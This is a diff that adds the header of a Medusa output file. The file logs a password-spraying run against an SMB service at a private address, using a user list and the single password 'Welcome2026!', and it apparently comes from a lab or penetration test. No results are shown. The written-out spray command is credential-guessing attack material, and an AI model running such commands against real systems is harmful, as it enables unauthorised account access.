@@ -1,0 +1,3 @@
+# Medusa v.2.3 (2026-12-16 20:31:29)
+# medusa -h 172.28.0.101 -U smb_users.txt -p Welcome2026! -M smbnt -t 1 -O spray_Welcome2026!.txt 
+# Medusa has finished (2026-12-16 20:31:29).
